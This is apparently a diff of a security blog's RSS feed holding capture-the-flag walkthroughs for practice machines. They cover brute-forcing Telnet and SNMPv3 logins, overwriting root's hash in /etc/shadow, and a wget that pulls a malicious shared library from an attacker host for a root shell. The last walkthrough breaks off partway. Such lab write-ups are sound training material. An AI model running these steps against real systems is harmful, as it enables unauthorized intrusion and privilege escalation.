+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget http://10.0.0.1:8000/librooter.so -O /lib/librooter.so
+</span></span><span style="display:flex;"><span>/home/alan/random <span style="color:#ae81ff">1</span>
+</span></span></code></pre></div><p>After several attempts, the hijacked function executed and provided a root shell.</p>
+<p><img alt="Root shell" loading="lazy" src="/images/hmv/random/28.png"></p>
+<p><img alt="Root verification" loading="lazy" src="/images/hmv/random/29.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>eleanor:ladybug
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:ihevathapowah
+</span></span><span style="display:flex;"><span>root:howiarrivedhere
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Lower2 - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnyx/lower2/</link>
       <pubDate>Sun, 01 Nov 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnyx/lower2/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform&lt;/strong&gt;: &lt;code&gt;Vulnyx&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty&lt;/strong&gt;: &lt;code&gt;Low&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS&lt;/strong&gt;: &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.10.10.2&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.10.10.4&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, discover exposed services, gain initial access through Telnet using a recovered password, and escalate privileges by abusing membership in the &lt;code&gt;shadow&lt;/code&gt; group, which allowed modification of &lt;code&gt;/etc/shadow&lt;/code&gt;.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.10.10.4 -b &lt;span style=&#34;color:#ae81ff&#34;&gt;500&lt;/span&gt; -- -sC -sV -A -oN nmap/init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack OpenSSH 9.2p1 Debian 2+deb12u4 (protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ssh-hostkey:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 a9:a8:52:f3:cd:ec:0d:5b:5f:f3:af:5b:3c:db:76:b6 (ECDSA)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTI1NgAAAAEAAABBBIzUvGOaZF4gJoYBGR4NrMZOj32x98uVDUQ0dY0RENRdIyokD8RvJG8g9g71aoh/20m4mcEEdSyp+eE9ABu1kwk=
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|   256 73:f5:8e:44:0c:b9:0a:e0:e7:31:0c:04:ac:7e:ff:fd (ED25519)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPrNZ9AQg+cgX4w0wabsDTAVeo9/VWThsF5efc2OzsFo
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;23/tcp open  telnet  syn-ack Netkit telnet-ssl telnetd
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack nginx 1.22.1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: nginx/1.22.1
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Site doesn&amp;#39;t have a title (text/html).
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Three services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Vulnyx Lower2 machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform</strong>: <code>Vulnyx</code></li>
+<li><strong>Difficulty</strong>: <code>Low</code></li>
+<li><strong>OS</strong>: <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.10.10.2</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.10.10.4</code></li>
+</ul>
+<p>The objective was to enumerate the target, discover exposed services, gain initial access through Telnet using a recovered password, and escalate privileges by abusing membership in the <code>shadow</code> group, which allowed modification of <code>/etc/shadow</code>.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.10.10.4 -b <span style="color:#ae81ff">500</span> -- -sC -sV -A -oN nmap/init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack OpenSSH 9.2p1 Debian 2+deb12u4 (protocol 2.0)
+</span></span><span style="display:flex;"><span>| ssh-hostkey:
+</span></span><span style="display:flex;"><span>|   256 a9:a8:52:f3:cd:ec:0d:5b:5f:f3:af:5b:3c:db:76:b6 (ECDSA)
+</span></span><span style="display:flex;"><span>| ecdsa-sha2-nistp256 AAAAE2VjZHNhLXNoYTItbmlzdHAyNTYAAAAIbmlzdHAyNTI1NgAAAAEAAABBBIzUvGOaZF4gJoYBGR4NrMZOj32x98uVDUQ0dY0RENRdIyokD8RvJG8g9g71aoh/20m4mcEEdSyp+eE9ABu1kwk=
+</span></span><span style="display:flex;"><span>|   256 73:f5:8e:44:0c:b9:0a:e0:e7:31:0c:04:ac:7e:ff:fd (ED25519)
+</span></span><span style="display:flex;"><span>|_ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIPrNZ9AQg+cgX4w0wabsDTAVeo9/VWThsF5efc2OzsFo
+</span></span><span style="display:flex;"><span>23/tcp open  telnet  syn-ack Netkit telnet-ssl telnetd
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack nginx 1.22.1
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET HEAD
+</span></span><span style="display:flex;"><span>|_http-server-header: nginx/1.22.1
+</span></span><span style="display:flex;"><span>|_http-title: Site doesn&#39;t have a title (text/html).
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span></code></pre></div><p>Three services were exposed:</p>
+<ul>
+<li>SSH on port 22</li>
+<li>Telnet on port 23</li>
+<li>HTTP (nginx) on port 80</li>
+</ul>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing to the website on port 80 only displayed the default nginx landing page.</p>
+<p><img alt="Default nginx landing page" loading="lazy" src="/images/vulnyx/lower2/http.png"></p>
+<p>I tried directory brute forcing to discover hidden directories and files.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>feroxbuster -u http://10.10.10.4/ <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -w /usr/share/seclist/Discovery/Web-Content/DirBuster-2007_directory-list-2.3-small.txt <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>  -x php,html,js,bak,py,sql,xml,phtml
+</span></span></code></pre></div><p>Unfortunately, nothing useful was discovered, so I moved on to the other exposed services.</p>
+<h3 id="ssh-enumeration">SSH Enumeration</h3>
+<p>I tried connecting to SSH as <code>root</code>.</p>
+<p><img alt="SSH root login attempt" loading="lazy" src="/images/vulnyx/lower2/ssh_root.png"></p>
+<p>Interestingly, the server displayed a welcome message referencing the <code>b.taylor</code> user.</p>
+<p>I also tried connecting as <code>b.taylor</code>, but SSH required a public key for authentication rather than accepting a password.</p>
+<p><img alt="SSH authentication attempt as b.taylor" loading="lazy" src="/images/vulnyx/lower2/try_ssh_btaylor.png"></p>
+<p>Since password authentication was not an option, I moved on to Telnet.</p>
+<h3 id="telnet-enumeration">Telnet Enumeration</h3>
+<p>Telnet was exposed on port 23, so I attempted to brute-force the service to find valid credentials.</p>
+<p>The attempt successfully recovered a password for the <code>b.taylor</code> account.</p>
+<p>The recovered credentials were:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>b.taylor:rockyou
+</span></span></code></pre></div><p>I used these credentials to log in through Telnet and obtained an interactive shell as <code>b.taylor</code>.</p>
+<p><img alt="Successful Telnet login as b.taylor" loading="lazy" src="/images/vulnyx/lower2/telnet_taylor.png"></p>
+<h2 id="initial-access">Initial Access</h2>
+<p>With the recovered credentials, I connected to the target through Telnet.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>telnet 10.10.10.4
+</span></span></code></pre></div><p>After authenticating as <code>b.taylor</code>, I had access to a shell on the target machine.</p>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="local-enumeration">Local Enumeration</h3>
+<p>As usual, I started by checking the user&rsquo;s sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p>There were no sudo permissions available.</p>
+<p><img alt="No sudo privileges available" loading="lazy" src="/images/vulnyx/lower2/no_priv.png"></p>
+<p>I also checked for <code>doas</code>, but it was not available on the machine.</p>
+<p>Next, I checked the groups that the current user belonged to.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>id
+</span></span></code></pre></div><p>The output revealed something interesting: <code>b.taylor</code> was a member of the <code>shadow</code> group.</p>
+<p><img alt="User group membership showing shadow" loading="lazy" src="/images/vulnyx/lower2/groups.png"></p>
+<h3 id="abusing-the-shadow-group">Abusing the Shadow Group</h3>
+<p>On Linux systems, the <code>shadow</code> group is associated with <code>/etc/shadow</code>, which stores password hashes for local user accounts.</p>
+<p>Since <code>b.taylor</code> belonged to this group, I checked the permissions on <code>/etc/shadow</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ls -l /etc/shadow
+</span></span></code></pre></div><p>The file was owned by the <code>shadow</code> group, meaning the current user had the ability to modify it.</p>
+<p><img alt="Permissions of the shadow file" loading="lazy" src="/images/vulnyx/lower2/prm_etc_shadow.png"></p>
+<p>To confirm the finding, I searched for files writable by the <code>shadow</code> group.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -writable -group shadow 2&gt;/dev/null | grep -Ev <span style="color:#e6db74">&#34;proc|home|sys|dev|tmp|run&#34;</span>
+</span></span></code></pre></div><p>The search confirmed that <code>/etc/shadow</code> was writable by the current user.</p>
+<p><img alt="Confirming shadow group write permissions" loading="lazy" src="/images/vulnyx/lower2/find_etc_shadow.png"></p>
+<h3 id="changing-the-root-password">Changing the Root Password</h3>
+<p>Since I could modify <code>/etc/shadow</code>, I could replace the root password hash with one that I controlled.</p>
+<p>I generated a new password hash using <code>mkpasswd</code>.</p>
+<p>Alternatively, OpenSSL can be used:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>openssl passwd -6
+</span></span></code></pre></div><p>I then replaced the existing root password hash in <code>/etc/shadow</code> with the newly generated hash.</p>
+<p>After updating the file, I switched to the root account using <code>su</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>su root
+</span></span></code></pre></div><p>I entered the password associated with the new hash and successfully obtained a root shell.</p>
+<p><img alt="Successful privilege escalation to root" loading="lazy" src="/images/vulnyx/lower2/su_root.png"></p>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Telnet
+</span></span><span style="display:flex;"><span>    b.taylor:rockyou
+</span></span></code></pre></div><h2 id="privilege-escalation-summary">Privilege Escalation Summary</h2>
+<p>The privilege escalation path was straightforward:</p>
+<ol>
+<li>Gain access as <code>b.taylor</code> through Telnet.</li>
+<li>Enumerate the user&rsquo;s group memberships.</li>
+<li>Discover that <code>b.taylor</code> belongs to the <code>shadow</code> group.</li>
+<li>Identify that <code>/etc/shadow</code> is writable by the group.</li>
+<li>Replace the root password hash.</li>
+<li>Switch to root using <code>su</code>.</li>
+</ol>
+<p>The misconfigured group permissions allowed a regular user to modify the system&rsquo;s password database and ultimately obtain root access.</p>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:edc9f5c55af87505033a20dd41931364
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:235aa90b688b711a87d5d15c6e34dada
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Sysadmins - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/sysadmins/</link>
       <pubDate>Sun, 16 Aug 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/sysadmins/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Platform:&lt;/strong&gt; HackSmarter&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Medium&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;OS:&lt;/strong&gt; &lt;code&gt;Linux&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.82.76&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target IP:&lt;/strong&gt; &lt;code&gt;10.1.142.188&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, obtain initial access, and escalate privileges to root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;enumeration&#34;&gt;Enumeration&lt;/h2&gt;
-&lt;h3 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h3&gt;
-&lt;h4 id=&#34;rustscan-tcp&#34;&gt;RustScan TCP&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.1.142.188 -- -sC -sV -A -oA nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;results&#34;&gt;Results&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;21/tcp   open  ftp     vsftpd 3.0.5
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp   open  http    nginx 1.24.0
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h4 id=&#34;nmap-udp&#34;&gt;Nmap UDP&lt;/h4&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;nmap --top-ports &lt;span style=&#34;color:#ae81ff&#34;&gt;100&lt;/span&gt; -sU 10.1.142.188
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h5 id=&#34;result&#34;&gt;Result&lt;/h5&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;161/udp  open  snmp    net-snmp SNMPv3
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;The scan revealed the following services:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Sysadmins machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Platform:</strong> HackSmarter</li>
+<li><strong>Difficulty:</strong> <code>Medium</code></li>
+<li><strong>OS:</strong> <code>Linux</code></li>
+<li><strong>Attacker IP:</strong> <code>10.200.82.76</code></li>
+<li><strong>Target IP:</strong> <code>10.1.142.188</code></li>
+</ul>
+<p>The objective was to enumerate the target, obtain initial access, and escalate privileges to root.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="port-scanning">Port Scanning</h3>
+<h4 id="rustscan-tcp">RustScan TCP</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.1.142.188 -- -sC -sV -A -oA nmap/rust
+</span></span></code></pre></div><h4 id="results">Results</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>21/tcp   open  ftp     vsftpd 3.0.5
+</span></span><span style="display:flex;"><span>22/tcp   open  ssh     OpenSSH 9.6p1 Ubuntu
+</span></span><span style="display:flex;"><span>80/tcp   open  http    nginx 1.24.0
+</span></span></code></pre></div><h4 id="nmap-udp">Nmap UDP</h4>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nmap --top-ports <span style="color:#ae81ff">100</span> -sU 10.1.142.188
+</span></span></code></pre></div><h5 id="result">Result</h5>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>161/udp  open  snmp    net-snmp SNMPv3
+</span></span></code></pre></div><p>The scan revealed the following services:</p>
+<table>
+	<thead>
+			<tr>
+					<th>Port</th>
+					<th>Service</th>
+					<th>Version</th>
+			</tr>
+	</thead>
+	<tbody>
+			<tr>
+					<td>21</td>
+					<td>FTP</td>
+					<td>vsftpd 3.0.5</td>
+			</tr>
+			<tr>
+					<td>22</td>
+					<td>SSH</td>
+					<td>OpenSSH 9.6p1</td>
+			</tr>
+			<tr>
+					<td>80</td>
+					<td>HTTP</td>
+					<td>nginx 1.24.0</td>
+			</tr>
+			<tr>
+					<td>161/udp</td>
+					<td>SNMP</td>
+					<td>net-snmp SNMPv3</td>
+			</tr>
+	</tbody>
+</table>
+<p>I started by enumerating the anonymous FTP service.</p>
+<hr>
+<h3 id="ftp-enumeration">FTP Enumeration</h3>
+<p>Anonymous login was enabled and contained a single file.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget ftp://10.1.142.188/data_breach_notification.txt
+</span></span></code></pre></div><p>The downloaded file was a notification informing users that a recent breach had leaked passwords and referenced a Pastebin page containing the compromised credentials.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>https://pastebin.com/mqPMU1cF
+</span></span></code></pre></div><p>I downloaded the leaked password list.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>wget https://pastebin.com/raw/mqPMU1cF -O compromised_password
+</span></span></code></pre></div><p>The file only contained passwords, so I continued gathering usernames before attempting any authentication attacks.</p>
+<hr>
+<h3 id="web-enumeration">Web Enumeration</h3>
+<p>Browsing the web application showed a company website for system administration services.</p>
+<p><img alt="Homepage" loading="lazy" src="/images/hsm/sysadmins/http.png"></p>
+<p>While browsing the site I identified the internal domain name.</p>
+<p><img alt="Domain" loading="lazy" src="/images/hsm/sysadmins/domain.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>sysadmins.hsm
+</span></span></code></pre></div><p>The contact page did not expose any obvious vulnerabilities.</p>
+<p><img alt="Contact Page" loading="lazy" src="/images/hsm/sysadmins/contact_page.png"></p>
+<p>Continuing enumeration revealed the company team members.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>waserby
+</span></span><span style="display:flex;"><span>helena
+</span></span><span style="display:flex;"><span>peter
+</span></span></code></pre></div><p><img alt="Team Page" loading="lazy" src="/images/hsm/sysadmins/team_page.png"></p>
+<p>With a list of usernames and leaked passwords, SNMP became the most interesting target.</p>
+<hr>
+<h3 id="snmp-enumeration">SNMP Enumeration</h3>
+<p>The service was running <strong>SNMPv3</strong>, which limited the available brute-force tools.</p>
+<p>I initially tested <code>snmpwn</code>, which successfully identified a valid username.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>waserby
+</span></span></code></pre></div><p><img alt="Valid User" loading="lazy" src="/images/hsm/sysadmins/found_user.png"></p>
+<p>Since the tool was unreliable, I switched to <strong>legba</strong> to perform a password-only attack.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>./legba snmp3 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --target 10.1.142.188 <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --username waserby <span style="color:#ae81ff">\
+</span></span></span><span style="display:flex;"><span>    --password compromised_password
+</span></span></code></pre></div><p>The attack successfully recovered the SNMP password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>waserby:butterfly
+</span></span></code></pre></div><p><img alt="Bruteforce" loading="lazy" src="/images/hsm/sysadmins/brute_snmp.png"></p>
+<p>Using the recovered credentials with <code>snmpwalk</code> exposed additional information.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>snmpwalk -v3 -u waserby -A butterfly -l authNoPriv 10.1.142.188
+</span></span></code></pre></div><p><img alt="SNMPWalk" loading="lazy" src="/images/hsm/sysadmins/snmpwalk_cmd.png"></p>
+<p>The SNMP data disclosed SSH credentials for <strong>helena</strong>.</p>
+<p><img alt="SSH Credentials" loading="lazy" src="/images/hsm/sysadmins/helena_creds.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>Using the recovered credentials:</p>
